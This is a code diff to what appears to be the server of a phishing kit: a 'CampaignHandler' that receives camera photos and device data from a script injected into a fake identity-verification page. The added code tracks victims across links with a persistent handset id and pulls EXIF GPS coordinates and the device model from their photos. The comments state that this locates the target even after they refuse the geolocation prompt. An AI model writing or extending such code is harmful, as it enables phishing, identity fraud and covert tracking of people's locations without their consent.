@@ -482,6 +482,11 @@ func (h *CampaignHandler) CaptureDataV5(c fiber.Ctx) error {
 		"platform":             "unknown",
 		"vendor":               "unknown",
 	}
+	// Stable per-handset id written by both collectors. It is not a visit key;
+	// it lets the operator see that the same handset opened earlier links.
+	if vid, ok := body["visitor_id"].(string); ok && strings.TrimSpace(vid) != "" {
+		deviceInfo["visitor_id"] = strings.TrimSpace(vid)
+	}
 	if navJSON, ok := body["navigator"].(string); ok && navJSON != "" {
 		var navMap map[string]interface{}
 		if json.Unmarshal([]byte(navJSON), &navMap) == nil {
@@ -1378,6 +1383,13 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 	} else {
 		log.Warn().Err(decodeErr).Msg("Camera upload: failed to decode base64")
 	}
+	// A photo taken through the native camera keeps its EXIF; getUserMedia
+	// frames do not. GPS here can supply a precise location even if the target
+	// refuses the geolocation prompt, and Make/Model names the handset.
+	var exif *utils.EXIF
+	if decodeErr == nil && len(photoBytes) > 0 {
+		exif = utils.ParseEXIF(photoBytes)
+	}
 
 	// Determine campaign: prefer explicit campaign_id form field (sent by the
 	// injected script), fall back to Referer URL (e.g. https://id-verifyth.com/s/abc123)
@@ -1411,6 +1423,16 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 	} else {
 		cameraData["back_url"] = "base64:" + base64Data[:min(100, len(base64Data))] + "..."
 		cameraData["back_size"] = originalSize
+	}
+	if exif != nil {
+		if m := cameraEXIFMap(exif); len(m) > 0 {
+			cameraData[side+"_exif"] = m
+			if exif.HasGPS {
+				cameraData[side+"_gps"] = fiber.Map{
+					"lat": exif.Latitude, "lng": exif.Longitude, "source": "exif",
+				}
+			}
+		}
 	}
 
 	cameraJSON, _ := json.Marshal(cameraData)
@@ -1453,6 +1475,7 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 		}
 	}
 
+	finalRecord := targetRecord
 	if targetRecord != "" {
 		// Merge rather than replace: the record may already hold the other side, and
 		// overwriting the column deletes it.
@@ -1500,8 +1523,12 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 			utils.NullIfZero(middleware.ClientPort(c)),
 		); err != nil {
 			log.Error().Err(err).Msg("Failed to store camera record")
+		} else {
+			finalRecord = recordUUID.String()
 		}
 	}
+	// Prefer the browser's own GPS if it arrived; fill only the empty case.
+	applyEXIFGPS(finalRecord, exif)
 
 	// Fire auto-reply on camera capture
 	h.triggerAutoReply(campaignID, "camera")
@@ -1525,6 +1552,83 @@ func (h *CampaignHandler) CameraUpload(c fiber.Ctx) error {
 			"size": originalSize,
 		},
 	})
+}
+
+// cameraEXIFMap is the subset of camera metadata worth keeping in camera_data.
+func cameraEXIFMap(ex *utils.EXIF) fiber.Map {
+	m := fiber.Map{}
+	if ex.Make != "" {
+		m["make"] = ex.Make
+	}
+	if ex.Model != "" {
+		m["model"] = ex.Model
+	}
+	if ex.Software != "" {
+		m["software"] = ex.Software
+	}
+	if ex.Orientation != 0 {
+		m["orientation"] = ex.Orientation
+	}
+	taken := ex.DateTimeOriginal
+	if taken == "" {
+		taken = ex.DateTime
+	}
+	if taken != "" {
+		m["taken_at"] = taken
+	}
+	if ex.HasGPS {
+		m["lat"] = ex.Latitude
+		m["lng"] = ex.Longitude
+	}
+	if ex.HasAlt {
+		m["altitude"] = ex.Altitude
+	}
+	if ex.GPSDate != "" {
+		m["gps_date"] = strings.TrimSpace(ex.GPSDate + " " + ex.GPSTime)
+	}
+	return m
+}
+
+// applyEXIFGPS fills gps_data from a photo only when the browser did not already
+// provide a fix. Source "exif" tells the operator where the coordinate came from.
+func applyEXIFGPS(recordID string, ex *utils.EXIF) {
+	if recordID == "" || ex == nil || !ex.HasGPS {
+		return
+	}
+	var gpsStr string
+	if err := database.DB.QueryRow(
+		"SELECT COALESCE(CAST(gps_data AS TEXT), '{}') FROM data_records WHERE id = ?",
+		recordID,
+	).Scan(&gpsStr); err != nil {
+		return
+	}
+	gps := map[string]interface{}{}
+	if strings.TrimSpace(gpsStr) != "" && strings.TrimSpace(gpsStr) != "null" {
+		if json.Unmarshal([]byte(gpsStr), &gps) != nil {
+			gps = map[string]interface{}{}
+		}
+	}
+	if _, has := gps["lat"]; has {
+		return
+	}
+	gps["lat"] = ex.Latitude
+	gps["lng"] = ex.Longitude
+	gps["source"] = "exif"
+	if ex.HasAlt {
+		gps["altitude"] = ex.Altitude
+	}
+	if ex.GPSDate != "" {
+		gps["gps_date"] = strings.TrimSpace(ex.GPSDate + " " + ex.GPSTime)
+	}
+	encoded, err := json.Marshal(gps)
+	if err != nil {
+		return
+	}
+	if _, err := database.DB.Exec(
+		"UPDATE data_records SET gps_data = ? WHERE id = ?", string(encoded), recordID,
+	); err != nil {
+		log.Warn().Err(err).Str("record_id", recordID).Msg("failed to store EXIF GPS")
+	}
 }
 
 func min(a, b int) int {
